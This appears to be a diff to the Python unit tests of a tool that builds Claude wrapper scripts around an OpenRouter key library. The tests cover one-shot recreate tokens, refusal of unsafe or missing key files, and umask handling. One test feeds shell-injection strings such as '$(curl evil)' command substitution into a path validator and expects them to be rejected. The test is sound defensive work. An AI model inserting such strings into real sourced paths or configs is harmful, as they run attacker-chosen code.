@@ -227,6 +227,10 @@ class _Create(_Wrappers):
         self.addCleanup(lambda: (os.environ.clear(), os.environ.update(self._env0)))
         os.environ["HOME"] = self.home
         os.environ.pop("OPENROUTER_POC_DIR", None)
+        self.lib = os.path.join(self.home, ".config", "openrouter-poc", "lib.sh")       # what the seed wrapper sources
+        os.makedirs(os.path.dirname(self.lib))
+        with open(self.lib, "w") as f:
+            f.write("or_key() { printf 'sk-or-stubkey'; }\n")
         os.environ["PATH"] = os.pathsep.join([self.bin, self.tools, "/usr/bin", "/bin", "/usr/sbin"])
         self.ccfg = os.path.join(self.tmp, "config.json")
         with open(self.ccfg, "w") as f:
@@ -454,6 +458,33 @@ class TestCreate(_Create):
             models.create_wrapper("claude-new")
         self.assertFalse(os.path.lexists(self.files("claude-new")[0]))
 
+    def test_recreate_token_is_one_shot(self):
+        self.litellm()
+        gone = os.path.join(self.bin, "claude-mix")
+        models.record_session("s1", gone, {"implementer": "or-high"}, "/repo")
+        code, out = models.api_wrapper_action({"action": "recreate", "path": gone})
+        tok = out["token"]
+        code, out = models.api_wrapper_action({"action": "recreate", "path": gone, "confirm": True, "token": tok})
+        self.assertEqual(code, 200, out)
+        os.unlink(gone)                                                          # gone again, same token within its TTL
+        d = json.load(open(config.MIX_FILE))
+        d.pop("created", None)                                                   # (as if the tracker had no record of building it)
+        json.dump(d, open(config.MIX_FILE, "w"))
+        code, out = models.api_wrapper_action({"action": "recreate", "path": gone, "confirm": True, "token": tok})
+        self.assertEqual(code, 400)
+        self.assertIn("already used", out["error"])
+        self.assertFalse(os.path.lexists(gone))
+
+    def test_key_source_refuses_unsafe_lib(self):
+        self.assertTrue(models.key_source_line().startswith(". "))               # 0644, owned by us: accepted
+        os.chmod(self.lib, 0o666)
+        self.assertEqual(models.key_source_line(), "")                           # group/world-writable: refused
+        os.chmod(self.lib, 0o644)
+        os.unlink(self.lib)
+        self.assertEqual(models.key_source_line(), "")                           # missing: refused
+        with self.assertRaises(models.ModelError):
+            models.create_wrapper("claude-new")
+
     def test_key_source_line_rejects_shell_metacharacters(self):
         for line in ('. "$(curl evil)/lib.sh"', '. "`x`/lib.sh"', '. "/a b/lib.sh"', ". /x/lib.sh"):
             with self.subTest(line=line):
@@ -474,9 +505,6 @@ class TestTemplateRuntime(_Create):
             with open(p, "w") as f:
                 f.write(text)
             os.chmod(p, 0o755)
-        os.makedirs(os.path.join(self.home, ".config", "openrouter-poc"))
-        with open(os.path.join(self.home, ".config", "openrouter-poc", "lib.sh"), "w") as f:
-            f.write("or_key() { printf 'sk-or-stubkey'; }\n")
         import socket
         with socket.socket() as s:
             s.bind(("127.0.0.1", 0))
@@ -536,6 +564,29 @@ class TestTemplateRuntime(_Create):
         p.wait()
         time.sleep(0.5)
         os.kill(pid, 0)                                                        # ...and the shared proxy survives
+
+    def test_first_run_keeps_caller_umask(self):
+        # L-4: the first-run `umask 077` for master.key must not leak into the exec'd Claude session
+        stub = os.path.join(self.tools, "claude")
+        with open(stub, "w") as f:
+            f.write('#!/bin/sh\numask >"$STUB_UMASK"\nexit 0\n')
+        os.chmod(stub, 0o755)
+        key = os.path.join(self.d, "master.key")
+        if os.path.exists(key):
+            os.unlink(key)
+        out = os.path.join(self.tmp, "umask")
+        old = os.umask(0o022)
+        try:
+            env = dict(os.environ, CLAUDE_WRAPPER_PORT=str(self.port), STUB_UMASK=out, STUB_DELAY="0",
+                       STUB_STARTED=os.path.join(self.tmp, "started"), STUB_CLAUDE_PID=os.path.join(self.tmp, "claude-u"))
+            p = subprocess.Popen([self.r["path"]], env=env, start_new_session=True, stdin=subprocess.DEVNULL,
+                                 stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            self.procs.append(p)
+            self.assertTrue(self.wait_for(out), "the wrapper never reached claude")
+        finally:
+            os.umask(old)
+        self.assertEqual(int(_body(out).strip(), 8), 0o022)
+        self.assertEqual(stat.S_IMODE(os.stat(key).st_mode), 0o600)
 
     def test_template_single_proxy_under_concurrent_start(self):
         # H3a: two panes starting at once start exactly one proxy
